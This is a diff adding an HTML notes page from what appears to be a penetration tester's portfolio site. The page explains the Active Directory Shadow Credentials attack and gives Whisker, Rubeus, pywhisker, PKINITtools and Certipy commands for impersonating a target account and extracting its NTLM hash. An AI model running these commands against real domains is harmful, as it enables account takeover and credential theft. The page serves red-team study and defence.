@@ -1,0 +1,233 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Shadow Credentials | Notes | evlion48</title>
+<meta name="description" content="Write your own public key into a target&#x27;s msDS-KeyCredentialLink and authenticate as them over PKINIT. No CA, no certificate chain.">
+<meta name="color-scheme" content="dark">
+
+<!-- GitHub Pages cannot send custom response headers, so the policy rides in
+     a meta tag. Note: frame-ancestors and report-to are ignored in meta form. -->
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self'; style-src 'self'; img-src 'self' data:; font-src 'self'; connect-src 'self'; base-uri 'none'; form-action 'none'; object-src 'none'; frame-src 'none'">
+<meta name="referrer" content="strict-origin-when-cross-origin">
+
+<link rel="canonical" href="https://mkawasmi.com/notes/shadow-credentials/">
+<link rel="stylesheet" href="/assets/css/terminal.css">
+<link rel="stylesheet" href="/assets/css/code.css">
+<link rel="icon" href="/assets/img/favicon.svg" type="image/svg+xml">
+<link rel="alternate" type="application/rss+xml" title="evlion48 RSS" href="/rss.xml">
+
+<meta property="og:type" content="article">
+<meta property="og:title" content="Shadow Credentials | Notes | evlion48">
+<meta property="og:description" content="Write your own public key into a target&#x27;s msDS-KeyCredentialLink and authenticate as them over PKINIT. No CA, no certificate chain.">
+<meta property="og:url" content="https://mkawasmi.com/notes/shadow-credentials/">
+<meta property="og:site_name" content="evlion48">
+<meta name="twitter:card" content="summary">
+
+</head>
+<body class="">
+<a class="skip-link" href="#main">Skip to content</a>
+
+<header class="topbar">
+  <div class="wrap topbar-inner">
+    <span class="prompt-line" aria-hidden="true">
+      <!-- The prompt shows who and where, no command. Site.write still accepts
+           a cmd= argument if you ever want it back: just re-add ls here. -->
+      <span class="prompt-user">evlion48@portfolio</span><span class="prompt-sign">:</span><span class="prompt-path">~/notes</span><span class="prompt-sign">$</span>
+    </span>
+    <nav class="nav" aria-label="Main">
+      <a href="/">~/</a>
+      <a href="/blog/">~/blog</a>
+      <a href="/writeups/">~/writeups</a>
+      <a href="/notes/" aria-current="page">~/notes</a>
+      <a href="/certs/">~/certs</a>
+      <a href="/recents/">~/recents</a>
+      <a href="/about/">~/about</a>
+    </nav>
+    <span class="nav-cta"><a class="btn btn-primary" href="/contact/">./contact</a></span>
+  </div>
+</header>
+
+<main id="main">
+<article class="wrap post" style="padding-top:2.5rem">
+  <header class="post-col">
+    <h1>Shadow Credentials<span class="cursor" aria-hidden="true"></span></h1>
+    <p class="meta dim" style="font-size:.85rem"><span class="badges"><span class="badge ">kerberos</span><span class="badge ">pkinit</span><span class="badge ">shadow-credentials</span><span class="badge ">acl-abuse</span><span class="badge ">active-directory</span></span></p>
+  </header>
+  <div class="note-jump post-col"><a class="btn btn-sm" href="#theory">theory</a><a class="btn btn-sm" href="#commands">commands</a></div>
+  <div class="prose post-col notes-body"><h2 id="theory">Theory</h2>
+<h3 id="understanding-the-two-authentication-worlds">Understanding the two authentication worlds</h3>
+<p>Before understanding Shadow Credentials you need to clearly understand the
+difference between the two ways PKINIT can work in AD, because this is exactly
+where the confusion with AD CS comes from.</p>
+<h4 id="method-1-certificate-trust-ad-cs-pki-based-pkinit">Method 1: certificate trust (AD CS, PKI-based PKINIT)</h4>
+<p>Authentication works like this:</p>
+<div class="codehilite"><pre><span></span><code>User has a certificate issued by the CA
+Certificate contains user&#39;s public key
+CA&#39;s signature makes it trusted
+
+Authentication flow:
+User -&gt; DC: AS-REQ with data signed by certificate&#39;s private key
+DC -&gt; validates CA&#39;s signature on certificate
+DC -&gt; verifies user owns private key
+DC -&gt; looks at SAN in certificate -&gt; issues TGT for that identity
+</code></pre></div>
+
+<p>The DC trusts the certificate <strong>because the CA signed it</strong>. The trust chain is:</p>
+<div class="codehilite"><pre><span></span><code>CA private key signs certificate
+  -&gt; DC trusts CA (via Group Policy)
+  -&gt; DC trusts the certificate
+  -&gt; DC trusts whoever the certificate says
+</code></pre></div>
+
+<h4 id="method-2-key-trust-msds-keycredentiallink">Method 2: key trust (msDS-KeyCredentialLink)</h4>
+<p>This is what Shadow Credentials abuses. No CA, no certificate.</p>
+<div class="codehilite"><pre><span></span><code>User&#39;s public key is stored DIRECTLY in AD
+in the msDS-KeyCredentialLink attribute of their account object
+
+Authentication flow:
+User -&gt; DC: AS-REQ with data signed by their private key
+DC -&gt; looks up user&#39;s account in AD
+DC -&gt; reads public key directly from msDS-KeyCredentialLink
+DC -&gt; verifies the signed data using that raw public key
+DC -&gt; issues TGT for that account
+</code></pre></div>
+
+<p>The DC trusts the key <strong>because it is stored directly in AD on that account's
+object</strong>. No CA needed. No certificate chain. Just raw public key
+cryptography.</p>
+<h3 id="the-shadow-credentials-attack">The Shadow Credentials attack</h3>
+<p>The attack is conceptually simple:</p>
+<div class="codehilite"><pre><span></span><code>Normal enrollment:
+User&#39;s device generates key pair
+Public key -&gt; stored in user&#39;s msDS-KeyCredentialLink by the enrollment process
+
+Shadow Credentials attack:
+ATTACKER generates key pair
+Attacker&#39;s public key -&gt; written into TARGET&#39;s msDS-KeyCredentialLink
+         |
+DC sees attacker&#39;s public key in target&#39;s attribute
+DC thinks: &quot;this key belongs to target&#39;s device&quot;
+Attacker authenticates with their private key
+DC verifies against the stored public key
+DC issues TGT for the TARGET
+Attacker has full access as the target
+</code></pre></div>
+
+<h3 id="getting-the-ntlm-hash">Getting the NTLM hash</h3>
+<p>After adding the attacker key to the target's <code>msDS-KeyCredentialLink</code> and
+getting a TGT as the target, you might also need the NTLM hash, for services
+that do not support Kerberos or for Pass-the-Hash.</p>
+<h4 id="the-problem">The problem</h4>
+<div class="codehilite"><pre><span></span><code>PKINIT gives you a TGT
+TGT is encrypted with krbtgt&#39;s key -&gt; you cannot decrypt it
+Inside the TGT would be the NTLM hash (in the PAC)
+But since you cannot decrypt the TGT -&gt; you cannot get the hash
+</code></pre></div>
+
+<h4 id="the-solution">The solution</h4>
+<div class="codehilite"><pre><span></span><code>U2U TGS request (requesting a ticket from yourself to yourself):
+Client -&gt; KDC: &quot;give me a TGS for MYSELF using MY OWN TGT as the service ticket&quot;
+KDC -&gt; extracts session key from client&#39;s TGT
+KDC -&gt; issues TGS encrypted with that session key
+Client CAN decrypt it (they have the session key from their own TGT)
+NTLM hash is extracted
+</code></pre></div>
+
+<p>Inside this decryptable U2U TGS is a PAC containing:</p>
+<div class="codehilite"><pre><span></span><code>PAC (Privilege Attribute Certificate):
+|-- User&#39;s SID
+|-- Group memberships
+|-- Other authorization data
+\-- NTLM_SUPPLEMENTAL_CREDENTIAL   &lt;- the NTLM hash is here
+</code></pre></div>
+
+<h3 id="full-attack-summary">Full attack summary</h3>
+<div class="codehilite"><pre><span></span><code>Prerequisite: GenericWrite/GenericAll over target account
+         |
+Enumerate existing keys (optional):
+Whisker.exe list /target:targetuser
+         |
+Add shadow credential:
+Whisker.exe add /target:targetuser
+  -&gt; generates key pair
+  -&gt; writes public key to target&#39;s msDS-KeyCredentialLink
+  -&gt; outputs Rubeus command + certificate + password
+         |
+Authenticate as target using the shadow credential:
+Rubeus.exe asktgt /user:targetuser /certificate:... /password:... /getcredentials /ptt
+  -&gt; PKINIT authentication
+  -&gt; DC reads msDS-KeyCredentialLink, finds your public key
+  -&gt; verifies your signed AS-REQ
+  -&gt; issues TGT for targetuser
+  -&gt; /getcredentials triggers U2U, extracts NTLM hash
+         |
+You now have:
+  -&gt; TGT for targetuser (valid Kerberos session)
+  -&gt; NTLM hash of targetuser (for Pass-the-Hash)
+  -&gt; full access as targetuser
+         |
+Cleanup:
+Whisker.exe remove /target:targetuser /deviceid:&lt;GUID&gt;
+</code></pre></div>
+
+<h2 id="commands">Commands</h2>
+<p><code>GenericAll</code>, <code>GenericWrite</code> or <code>AddKeyCredentialLink</code> rights over the target
+are needed to perform the attack.</p>
+<h3 id="windows">Windows</h3>
+<p>Display the value of the <code>msDS-KeyCredentialLink</code> attribute.</p>
+<div class="codehilite"><pre><span></span><code><span class="p">.\</span><span class="n">Whisker</span><span class="p">.</span><span class="n">exe</span> <span class="n">list</span> <span class="p">/</span><span class="n">target</span><span class="p">:&lt;</span><span class="n">TARGET</span><span class="p">&gt;</span>
+</code></pre></div>
+
+<p>Add the certificate.</p>
+<div class="codehilite"><pre><span></span><code><span class="p">.\</span><span class="n">Whisker</span><span class="p">.</span><span class="n">exe</span> <span class="n">add</span> <span class="p">/</span><span class="n">target</span><span class="p">:&lt;</span><span class="n">TARGET</span><span class="p">&gt;</span>
+</code></pre></div>
+
+<p>That generates a Rubeus command to request the TGT.</p>
+<div class="codehilite"><pre><span></span><code><span class="p">.\</span><span class="n">Rubeus</span><span class="p">.</span><span class="n">exe</span> <span class="n">asktgt</span> <span class="p">/</span><span class="n">user</span><span class="p">:&lt;</span><span class="n">TARGET</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">certificate</span><span class="p">:&lt;</span><span class="n">BASE64_PFX</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">password</span><span class="p">:</span><span class="s2">&quot;&lt;PFX_PASSWORD&gt;&quot;</span> <span class="p">/</span><span class="n">domain</span><span class="p">:&lt;</span><span class="n">DOMAIN</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">dc</span><span class="p">:&lt;</span><span class="n">DC_FQDN</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">getcredentials</span> <span class="p">/</span><span class="n">show</span> <span class="p">/</span><span class="n">nowrap</span>
+</code></pre></div>
+
+<p><code>getcredentials</code> performs the U2U request to get the NTLM hash.</p>
+<p>Pass the ticket.</p>
+<div class="codehilite"><pre><span></span><code><span class="p">.\</span><span class="n">Rubeus</span><span class="p">.</span><span class="n">exe</span> <span class="n">ptt</span> <span class="p">/</span><span class="n">ticket</span><span class="p">:&lt;</span><span class="n">TICKET</span><span class="p">&gt;</span>
+</code></pre></div>
+
+<p>Clean up afterwards.</p>
+<div class="codehilite"><pre><span></span><code><span class="p">.\</span><span class="n">Whisker</span><span class="p">.</span><span class="n">exe</span> <span class="n">remove</span> <span class="p">/</span><span class="n">target</span><span class="p">:&lt;</span><span class="n">TARGET</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">deviceid</span><span class="p">:&lt;</span><span class="n">GUID</span><span class="p">&gt;</span>
+</code></pre></div>
+
+<h3 id="linux">Linux</h3>
+<p>Add the certificate.</p>
+<div class="codehilite"><pre><span></span><code>python3<span class="w"> </span>pywhisker.py<span class="w"> </span>-d<span class="w"> </span>&lt;DOMAIN&gt;<span class="w"> </span>-u<span class="w"> </span>&lt;USER&gt;<span class="w"> </span>-p<span class="w"> </span>&lt;PASSWORD&gt;<span class="w"> </span>--target<span class="w"> </span>&lt;TARGET&gt;<span class="w"> </span>--action<span class="w"> </span>add
+</code></pre></div>
+
+<p>Request the TGT, using the PKINITtools toolkit.</p>
+<div class="codehilite"><pre><span></span><code>python3<span class="w"> </span>gettgtpkinit.py<span class="w"> </span>-cert-pfx<span class="w"> </span>../pywhisker/&lt;NAME&gt;.pfx<span class="w"> </span>-pfx-pass<span class="w"> </span>&lt;PFX_PASSWORD&gt;<span class="w"> </span>&lt;DOMAIN&gt;/&lt;TARGET&gt;<span class="w"> </span>x.ccache
+</code></pre></div>
+
+<blockquote>
+<p><strong>Note:</strong> the parameters come from the output of the previous command.</p>
+</blockquote>
+<p>Extract the NTLM hash.</p>
+<div class="codehilite"><pre><span></span><code><span class="nv">KRB5CCNAME</span><span class="o">=</span>x.ccache<span class="w"> </span>python3<span class="w"> </span>getnthash.py<span class="w"> </span>-key<span class="w"> </span>&lt;AS_REP_KEY&gt;<span class="w"> </span>&lt;DOMAIN&gt;/&lt;TARGET&gt;
+</code></pre></div>
+
+<p>Or do the whole chain automatically with Certipy: add key, request TGT,
+extract hash, then clean up.</p>
+<div class="codehilite"><pre><span></span><code>certipy-ad<span class="w"> </span>shadow<span class="w"> </span>auto<span class="w"> </span>-u<span class="w"> </span><span class="s1">&#39;&lt;USER&gt;@&lt;DOMAIN&gt;&#39;</span><span class="w"> </span>-p<span class="w"> </span><span class="s1">&#39;&lt;PASSWORD&gt;&#39;</span><span class="w"> </span>-account<span class="w"> </span><span class="s1">&#39;&lt;TARGET&gt;&#39;</span><span class="w"> </span>-dc-ip<span class="w"> </span><span class="s1">&#39;&lt;DC_IP&gt;&#39;</span>
+</code></pre></div></div>
+  <footer class="post-col post-foot">
+    <a class="btn" href="/notes/">cd ..</a>
+  </footer>
+</article>
+</main>
+
+<footer class="site-footer">
+  <div class="wrap foot-inner">
+    <span>&copy; 2026 evlion48</span>
+  </div>
+</footer>
+<script type="module" src="/assets/js/copy.js"></script>
+</body>
+</html>
